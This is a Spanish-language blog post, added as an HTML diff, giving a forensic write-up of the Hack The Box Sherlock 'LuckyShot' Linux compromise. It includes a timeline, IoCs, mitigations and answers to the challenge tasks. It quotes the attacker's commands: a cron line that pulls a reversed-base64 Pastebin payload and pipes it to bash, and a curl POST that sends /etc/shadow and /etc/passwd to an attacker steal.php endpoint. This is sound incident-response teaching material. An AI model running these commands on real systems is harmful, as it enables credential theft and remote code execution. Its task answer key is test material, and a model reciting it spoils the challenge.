@@ -1,0 +1,466 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  
+    <title>Análisis Forense de un Servidor Linux Comprometido - HTB Sherlock: LuckyShot :: The Netrunner Blog</title>
+  
+  <meta http-equiv="content-type" content="text/html; charset=utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="description" content="DFIR en Linux" />
+<meta name="keywords" content="" />
+
+  <meta name="robots" content="noodp" />
+
+<link rel="canonical" href="https://ratfl.github.io/Netrunner/posts/luckyshot/" />
+
+
+
+
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/buttons.min.86f6b4c106b6c6eb690ae5203d36b442c1f66f718ff4e8164fa86cf6c61ad641.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/code.min.d529ea4b2fb8d34328d7d31afc5466d5f7bc2f0bc9abdd98b69385335d7baee4.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/fonts.min.5bb7ed13e1d00d8ff39ea84af26737007eb5051b157b86fc24487c94f3dc8bbe.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/footer.min.eb8dfc2c6a7eafa36cd3ba92d63e69e849e2200e0002a228d137f236b09ecd75.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/gist.min.a751e8b0abe1ba8bc53ced52a38b19d8950fe78ca29454ea8c2595cf26aad5c0.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/header.min.75c7eb0e2872d95ff48109c6647d0223a38db52e2561dd87966eb5fc7c6bdac6.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/main.min.36833afd348409fc6c3d09d0897c5833d9d5bf1ff31f5e60ea3ee42ce2b1268c.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/menu.min.3c17467ebeb3d38663dce68f71f519901124fa5cbb4519b2fb0667a21e9aca39.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/pagination.min.bbb986dbce00a5ce5aca0504b7925fc1c581992a4bf57f163e5d69cc1db7d836.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/post.min.e6dddd258e64c83e05cec0cd49c05216742d42fc8ecbfbe6b67083412b609bd3.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/syntax.min.a0773cce9310cb6d8ed23e50f005448facf29a53001b57e038828daa466b25c0.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/terminal.min.e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855.css">
+
+  
+  <link rel="stylesheet" href="https://ratfl.github.io/Netrunner/css/terms.min.b81791663c3790e738e571cdbf802312390d30e4b1d8dc9d814a5b5454d0ac11.css">
+
+
+
+
+
+
+
+<link rel="shortcut icon" href="https://ratfl.github.io/Netrunner/favicon.png">
+<link rel="apple-touch-icon" href="https://ratfl.github.io/Netrunner/apple-touch-icon.png">
+
+
+<meta name="twitter:card" content="summary" />
+
+
+
+<meta property="og:locale" content="en" />
+<meta property="og:type" content="article" />
+<meta property="og:title" content="Análisis Forense de un Servidor Linux Comprometido - HTB Sherlock: LuckyShot">
+<meta property="og:description" content="DFIR en Linux" />
+<meta property="og:url" content="https://ratfl.github.io/Netrunner/posts/luckyshot/" />
+<meta property="og:site_name" content="The Netrunner Blog" />
+
+  <meta property="og:image" content="https://ratfl.github.io/Netrunner/og-image.png">
+
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="627">
+
+
+  <meta property="article:published_time" content="2026-05-21 00:00:00 &#43;0000 UTC" />
+
+
+
+
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/Netrunner/css/custom.css">
+
+
+</head>
+<body>
+
+
+<div class="container">
+
+  <header class="header">
+  <div class="header__inner">
+    <div class="header__logo">
+      <a href="https://ratfl.github.io/Netrunner/">
+        <div class="logo" style="font-family: monospace;">
+          The Netrunner Blog
+        </div>
+      </a>
+      
+    </div>
+  </div>
+</header>
+
+
+  <div class="content">
+    
+<article class="post">
+  <h1 class="post-title">
+    <a href="https://ratfl.github.io/Netrunner/posts/luckyshot/">Análisis Forense de un Servidor Linux Comprometido - HTB Sherlock: LuckyShot</a>
+  </h1>
+  <div class="post-meta"><time class="post-date">2026-05-21</time></div>
+
+  
+    <span class="post-tags">
+      
+      #<a href="https://ratfl.github.io/Netrunner/tags/dfir/">DFIR</a>&nbsp;
+      
+      #<a href="https://ratfl.github.io/Netrunner/tags/blueteam/">BlueTeam</a>&nbsp;
+      
+      #<a href="https://ratfl.github.io/Netrunner/tags/linuxforensic/">LinuxForensic</a>&nbsp;
+      
+    </span>
+  
+  
+
+
+  
+
+  <div class="post-content"><div>
+        <p> </p>
+<p><img src="1.png" alt="Fig 1"></p>
+<p> </p>
+<p> </p>
+<h2 id="el-incidente">El incidente:<a href="#el-incidente" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p>El gerente de TI de Techniqua-Solutions Corp es responsable de la gestión de la infraestructura de la empresa. Como parte de su trabajo diario, accede frecuentemente a los servidores y estaciones de trabajo de la compañía. Una mañana, descubrió que faltaban varios archivos críticos de la empresa, mientras que otros habían sido modificados o reemplazados por archivos desconocidos. Preocupado por una posible brecha de seguridad, informó del problema al equipo de seguridad. Como analistas de respuesta a incidentes, realizaremos un análisis forense digital sobre la imagen provista del sistema afectado (apodado <code>LuckyShot</code>).</p>
+<p>A través de esta investigación, rastrearemos el ciclo de vida completo del ataque: desde el acceso inicial mediante fuerza bruta automatizada, pasando por el volcado de credenciales y exfiltración de datos, hasta el establecimiento de múltiples mecanismos de persistencia avanzados y el robo final de la base de datos de contraseñas del sistema <code>(/etc/shadow)</code>.</p>
+<p>&ldquo;Este análisis se realizó resolviendo el escenario LuckyShot de Hack The Box. Para los entusiastas de la plataforma, he incluido marcadores de las Tasks correspondientes al final de cada fase para facilitar el seguimiento del reto.&rdquo;</p>
+<p> </p>
+<p> </p>
+<h2 id="-detalles-del-entorno-técnico">🔍 Detalles del Entorno Técnico<a href="#-detalles-del-entorno-técnico" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<ul>
+<li>
+<p><code>Sistema Objetivo</code>: Servidor Linux (LuckyShot)</p>
+</li>
+<li>
+<p><code>Dirección IP del Atacante</code>: 192.168.161.198 (Asociado al usuario kali e infraestructura remota)</p>
+</li>
+<li>
+<p><code>Cuenta Comprometida</code>: administrator (con privilegios de sudo)</p>
+</li>
+<li>
+<p><code>Impacto</code>: Exfiltración de archivos confidenciales, despliegue de malware, creación de usuarios no autorizados y filtración del archivo shadow.</p>
+</li>
+</ul>
+<p> </p>
+<p> </p>
+<h2 id="-metodología-de-investigación-y-análisis-fase-por-fase">🛠️ Metodología de Investigación y Análisis Fase por Fase<a href="#-metodología-de-investigación-y-análisis-fase-por-fase" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<h2 id="fase-1-vector-de-acceso-inicial-y-auditoría-de-red">Fase 1: Vector de Acceso Inicial y Auditoría de Red<a href="#fase-1-vector-de-acceso-inicial-y-auditoría-de-red" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p>La investigación comenzó analizando el estado de la red y las reglas del firewall para determinar cómo el atacante logró conectarse al servidor. Al inspeccionar el archivo de configuración <code>ufw_status_verbose.txt</code>, identificamos una mala práctica en la configuración de seguridad:</p>
+<p><img src="2.png" alt="Fig 2"></p>
+<ul>
+<li>El servicio <code>SSH (Puerto 22)</code> se encontraba expuesto al internet global (<code>Anywhere</code>), permitiendo que cualquier entidad externa realizara intentos de conexión sin restricciones.</li>
+</ul>
+<p> </p>
+<p> </p>
+<h2 id="fase-2-análisis-de-logs-de-autenticación-authlog">Fase 2: Análisis de Logs de Autenticación (auth.log)<a href="#fase-2-análisis-de-logs-de-autenticación-authlog" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p>Con el puerto 22 expuesto, procedimos a auditar <code>/var/log/auth.log</code>. Identificamos un ataque masivo y automatizado de Fuerza Bruta SSH dirigido inicialmente contra la cuenta root desde la IP externa 192.168.161.198:</p>
+<p><img src="3.png" alt="Fig 3"></p>
+<p> </p>
+<p>Al filtrar por inicios de sesión exitosos (<code>Accepted password</code>), descubrimos que el atacante pivotó su objetivo hacia la cuenta administrator, logrando el acceso exitoso:</p>
+<p><img src="4.png" alt="Fig 4"></p>
+<ul>
+<li>Timestamp del Primer Acceso: <code>2025-02-10 19:39:03</code></li>
+</ul>
+<p> </p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>📌 Resolución de Tasks HTB relacionadas:
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>   - Task 1 (Method used for access): SSH Brute Force
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>   - Task 2 (Timestamp of successful login): 2025-02-10 19:39:03
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>   - Task 3 (Compromised user account): administrator
+</span></span></code></pre></div><p> </p>
+<p> </p>
+<hr>
+<p> </p>
+<p> </p>
+<h2 id="fase-3-post-explotación-y-reconocimiento">Fase 3: Post-Explotación y Reconocimiento<a href="#fase-3-post-explotación-y-reconocimiento" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p>Una vez dentro del sistema, el historial de comandos (<code>.bash_history</code>) reveló las acciones de reconocimiento del atacante. El primer comando ejecutado para verificar sus capacidades de privilegios en el entorno fue:</p>
+<p><img src="5.png" alt="Fig 5"></p>
+<p>Al confirmar que la cuenta pertenecía a un grupo con capacidad de escalada, el atacante procedió a ejecutar comandos como root utilizando sudo.</p>
+<p> </p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>📌 Resolución de Tasks HTB relacionadas:
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span> - Task 4 (Command executed to check user privileges): groups administrator
+</span></span></code></pre></div><p> </p>
+<p> </p>
+<hr>
+<p> </p>
+<p> </p>
+<h2 id="fase-4-volcado-de-credenciales-credential-dumping"><strong>Fase 4: Volcado de Credenciales (Credential Dumping)</strong><a href="#fase-4-volcado-de-credenciales-credential-dumping" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p>Para expandir su control, el adversario instaló dependencias del sistema (<code>git y python3-pip</code>) para clonar y preparar un recolector automatizado de credenciales en el directorio temporal:</p>
+<p><img src="6.png" alt="Fig 6"></p>
+<p><img src="7.png" alt="Fig 7"></p>
+<p> </p>
+<ul>
+<li>Herramienta Utilizada: <code>LaZagne</code>, un script de código abierto diseñado para extraer contraseñas almacenadas en múltiples subsistemas y memorias del sistema operativo.</li>
+</ul>
+<p> </p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>📌 Resolución de Tasks HTB relacionadas:
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>   - Task 5 (First tool downloaded to extract credentials): LaZagne.
+</span></span></code></pre></div><p> </p>
+<p> </p>
+<hr>
+<p> </p>
+<p> </p>
+<h2 id="fase-5-exfiltración-de-datos-inicial">Fase 5: Exfiltración de Datos Inicial<a href="#fase-5-exfiltración-de-datos-inicial" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p>El atacante localizó archivos críticos con extensiones de texto plano y utilizó herramientas nativas del sistema para exfiltrarlos de forma cifrada hacia su propia infraestructura:</p>
+<p><img src="8.png" alt="Fig 8"></p>
+<ul>
+<li>Identidad del Atacante: A través de la sintaxis del comando, confirmamos que el usuario en la máquina remota es <code>kali</code> y el hostname es <code>kali</code>.</li>
+</ul>
+<p> </p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>📌 Resolución de Tasks HTB relacionadas:
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    - Task 6 (Command-line tool used for exfiltration): scp.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    - Task 7 (IP address of the remote machine): 192.168.161.198.
+</span></span></code></pre></div><p> </p>
+<p> </p>
+<hr>
+<p> </p>
+<p> </p>
+<h2 id="fase-6-persistencia-oculta-mecanismo-1-backdoor-en-shell">Fase 6: Persistencia Oculta (Mecanismo 1: Backdoor en Shell)<a href="#fase-6-persistencia-oculta-mecanismo-1-backdoor-en-shell" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p>El análisis del archivo .bashrc en el directorio del usuario root (<code>root/root/.bashrc</code>) reveló una línea maliciosa inyectada en el fondo (Línea 100):</p>
+<p><img src="9.png" alt="Fig 9"></p>
+<ul>
+<li>El atacante utilizó <code>ncat</code> para levantar un oyente (listener) en segundo plano en el puerto <code>7575</code>. Cada vez que un usuario interactúe con una shell no interactiva de Bash, el puerto se abrirá automáticamente para servir de puerta trasera.</li>
+</ul>
+<p> </p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>📌 Resolución de Tasks HTB relacionadas:
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    - Task 8 (Name of the file that starts the listener on the lowest port): .bashrc
+</span></span></code></pre></div><p> </p>
+<p> </p>
+<hr>
+<p> </p>
+<p> </p>
+<h2 id="fase-7-creación-de-cuenta-para-persistencia-mecanismo-2-nuevo-usuario">Fase 7: Creación de Cuenta para Persistencia (Mecanismo 2: Nuevo Usuario)<a href="#fase-7-creación-de-cuenta-para-persistencia-mecanismo-2-nuevo-usuario" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p>Para garantizar el reingreso sin depender de la cuenta comprometida original, el atacante utilizó comandos de administración para registrar una nueva cuenta legítima en el sistema:</p>
+<p><img src="10.png" alt="Fig 10"></p>
+<ul>
+<li>Usuario Creado: <code>Regev</code></li>
+<li>Timestamp de Creación: <code>2025-02-10 20:11:21</code> (Identificado mediante la correlación de eventos en auth.log).</li>
+</ul>
+<p> </p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>📌 Resolución de Tasks HTB relacionadas:
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>   - Task 9 (Username and hostname associated with the attacker): kali / kali
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>   - Task 10 (Name of the created user for persistence): Regev
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>   - Task 11 (Exact timestamp when the new user was created): 2025-02-10 20:11:21
+</span></span></code></pre></div><p> </p>
+<p> </p>
+<hr>
+<p> </p>
+<p> </p>
+<h2 id="fase-8-persistencia-y-ejecución-de-malware-mecanismo-3-tarea-programada">Fase 8: Persistencia y Ejecución de Malware (Mecanismo 3: Tarea Programada)<a href="#fase-8-persistencia-y-ejecución-de-malware-mecanismo-3-tarea-programada" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p>El atacante ejecutó un script malicioso inicial denominado <code>sys_monitor.sh</code> (con hash SHA1: 3ae5dea716a4f7bfb18046bfba0553ea01021c75). Este script configuró una tarea programada maliciosa dentro del directorio de persistencia de Linux en <code>/etc/cron.d/syscheck</code>.</p>
+<p>El archivo contenía el siguiente comando diseñado para evadir detecciones y descargar código remoto dinámico:</p>
+<p><img src="11.png" alt="Fig 11"></p>
+<p> </p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span> 📌 Resolución de Tasks HTB relacionadas:
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>   - Task 12 (SHA1 hash of the malicious script): 3ae5dea716a4f7bfb18046bfba0553ea01021c75
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>   - Task 13 (Full command responsible for retrieving the remote payload): command -v curl &gt;/dev/null 2&gt;&amp;1 || (apt update &amp;&amp; apt install -y curl) &amp;&amp; curl -fsSL https://pastebin.com/raw/SAuEez0S | rev | base64 -d | bash
+</span></span></code></pre></div><p> </p>
+<hr>
+<p> </p>
+<p> </p>
+<h2 id="fase-9-deofuscación-del-payload-y-exfiltración-de-la-base-de-datos-de-hashes">Fase 9: Deofuscación del Payload y Exfiltración de la Base de Datos de Hashes<a href="#fase-9-deofuscación-del-payload-y-exfiltración-de-la-base-de-datos-de-hashes" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p>Al extraer y analizar la cadena alojada en el servicio legítimo Pastebin (<a href="https://pastebin.com/raw/SAuEez0S)">https://pastebin.com/raw/SAuEez0S)</a>, descubrimos que el atacante aplicó una técnica de ofuscación simple (Inversión de caracteres de derecha a izquierda + Codificación Base64).</p>
+<p><img src="12.png" alt="Fig 12"></p>
+<p> </p>
+<p>Al aplicar el proceso inverso en nuestra terminal de análisis forense:</p>
+<p><img src="13.png" alt="Fig 13"></p>
+<p> </p>
+<p>Logramos obtener los comandos finales que el malware ejecutó directamente en la memoria del servidor para extraer los archivos más sensibles del sistema operativo:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>base64 /etc/shadow | curl -X POST -d @- http://192.168.161.198/steal.php
+</span></span><span style="display:flex;"><span>base64 /etc/passwd | curl -X POST -d @- http://192.168.161.198/steal.php
+</span></span></code></pre></div><ul>
+<li>Impacto Final: El atacante logró robar de forma exitosa los hashes de las contraseñas de todos los usuarios del sistema (<code>/etc/shadow</code>), permitiéndole realizar un craqueo offline de las mismas.</li>
+</ul>
+<p> </p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-text" data-lang="text"><span style="display:flex;"><span> 📌 Resolución de Tasks HTB relacionadas:
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>   - Task 14 (Command ran to extract the more sensitive file): base64 /etc/shadow | curl -X POST -d @- http://192.168.161.198/steal.php
+</span></span></code></pre></div><p> </p>
+<p> </p>
+<hr>
+<p> </p>
+<p> </p>
+<h2 id="-línea-de-tiempo-de-los-eventos-timeline">📊 Línea de Tiempo de los Eventos (Timeline)<a href="#-línea-de-tiempo-de-los-eventos-timeline" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p> </p>
+<table>
+  <thead>
+      <tr>
+          <th style="text-align: left">Timestamp (UTC/Local)</th>
+          <th style="text-align: left">Fuente del Artefacto</th>
+          <th style="text-align: left">Descripción del Evento</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td style="text-align: left"><strong>2025-02-10 19:38:19</strong></td>
+          <td style="text-align: left"><code>/var/log/auth.log</code></td>
+          <td style="text-align: left">Inicio del ataque automatizado de fuerza bruta SSH desde la IP <code>192.168.161.198</code>.</td>
+      </tr>
+      <tr>
+          <td style="text-align: left"><strong>2025-02-10 19:39:03</strong></td>
+          <td style="text-align: left"><code>/var/log/auth.log</code></td>
+          <td style="text-align: left"><strong>Acceso Inicial:</strong> Autenticación exitosa en la cuenta <code>administrator</code>.</td>
+      </tr>
+      <tr>
+          <td style="text-align: left"><strong>2025-02-10 19:44:41</strong></td>
+          <td style="text-align: left"><code>.bash_history</code></td>
+          <td style="text-align: left">Ejecución de <code>groups administrator</code> e instalación de dependencias de software (<code>git</code>).</td>
+      </tr>
+      <tr>
+          <td style="text-align: left"><strong>2025-02-10 19:45:32</strong></td>
+          <td style="text-align: left"><code>.bash_history</code></td>
+          <td style="text-align: left">Despliegue y ejecución de la herramienta de dumping de credenciales <code>LaZagne</code>.</td>
+      </tr>
+      <tr>
+          <td style="text-align: left"><strong>2025-02-10 ~Post-dump</strong></td>
+          <td style="text-align: left"><code>.bash_history</code></td>
+          <td style="text-align: left">Exfiltración de archivos confidenciales (<code>Passwords_Backup.txt</code>) vía <code>scp</code> a la IP atacante.</td>
+      </tr>
+      <tr>
+          <td style="text-align: left"><strong>2025-02-10 20:11:19</strong></td>
+          <td style="text-align: left"><code>/var/log/auth.log</code></td>
+          <td style="text-align: left">Ejecución del script malicioso <code>./sys_monitor.sh</code> con privilegios de root.</td>
+      </tr>
+      <tr>
+          <td style="text-align: left"><strong>2025-02-10 20:11:21</strong></td>
+          <td style="text-align: left"><code>/var/log/auth.log</code></td>
+          <td style="text-align: left"><strong>Persistencia:</strong> Creación de la cuenta de usuario no autorizada <code>Regev</code>.</td>
+      </tr>
+      <tr>
+          <td style="text-align: left"><strong>2025-02-10 ~Post-Pers</strong></td>
+          <td style="text-align: left"><code>/etc/cron.d/syscheck</code></td>
+          <td style="text-align: left">Activación de la tarea cron que descarga y ejecuta el payload de Pastebin para robar <code>/etc/shadow</code>.</td>
+      </tr>
+  </tbody>
+</table>
+<p> </p>
+<p> </p>
+<hr>
+<p> </p>
+<p> </p>
+<h2 id="-indicadores-de-compromiso-iocs">🛡️ Indicadores de Compromiso (IoCs)<a href="#-indicadores-de-compromiso-iocs" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<p><code>Direcciones IP enemigas</code>: 192.168.161.198</p>
+<p><code>Nombres de Usuario de Persistencia</code>: Regev</p>
+<p><code>URLs Maliciosas</code>:</p>
+<ul>
+<li>
+<p><a href="https://pastebin.com/raw/SAuEez0S">https://pastebin.com/raw/SAuEez0S</a></p>
+</li>
+<li>
+<p>http://192.168.161.198/steal.php</p>
+</li>
+</ul>
+<p><code>Archivos Modificados/Creados</code>:</p>
+<ul>
+<li>
+<p>/tmp/sys_monitor.sh (SHA1: 3ae5dea716a4f7bfb18046bfba0553ea01021c75)</p>
+</li>
+<li>
+<p>/root/.bashrc (Modificado con oyente ncat)</p>
+</li>
+<li>
+<p>/etc/cron.d/syscheck (Tarea programada maliciosa)</p>
+</li>
+</ul>
+<p> </p>
+<hr>
+<p> </p>
+<p> </p>
+<h2 id="-lecciones-aprendidas-y-recomendaciones-de-mitigación">💡 Lecciones Aprendidas y Recomendaciones de Mitigación<a href="#-lecciones-aprendidas-y-recomendaciones-de-mitigación" class="hanchor" ariaLabel="Anchor">#</a> </h2>
+<ol>
+<li>
+<p>Defensa Perimetral Deficiente: Nunca se debe permitir el acceso SSH entrante desde cualquier IP (Anywhere). Se debe restringir el puerto 22 únicamente a subredes de gestión interna o rangos VPN corporativos confiables.</p>
+</li>
+<li>
+<p>Ausencia de Bloqueo ante Fuerza Bruta: Es imperativo implementar herramientas como Fail2Ban o CrowdSec para bloquear de forma automatizada las direcciones IP que generen múltiples fallas de autenticación consecutivas.</p>
+</li>
+<li>
+<p>Mapeo de Tareas Cron: Se debe establecer un monitoreo continuo sobre directorios de tareas del sistema como /etc/cron.d/ para alertar ante la creación de scripts que utilicen herramientas de red (curl, wget) hacia dominios o IPs externas no listadas en la línea base de la empresa.</p>
+</li>
+</ol>
+<p> </p>
+<p> </p>
+<p> </p>
+<p><img src="14.png" alt="Fig 14"></p>
+
+      </div></div>
+
+  
+
+  
+    
+
+  
+</article>
+
+  </div>
+
+  
+    <footer class="footer">
+  <div class="footer__inner">
+    
+      <div class="copyright">
+        <span>© 2026 Powered by <a href="https://gohugo.io">Hugo</a></span>
+    
+      <span>:: <a href="https://github.com/panr/hugo-theme-terminal" target="_blank">Theme</a> made by <a href="https://github.com/panr" target="_blank">panr</a></span>
+      </div>
+  </div>
+</footer>
+
+
+
+
+
+
+<script type="text/javascript" src="/Netrunner/bundle.min.js"></script>
+
+
+
+
+
+  
+</div>
+
+</body>
+</html>
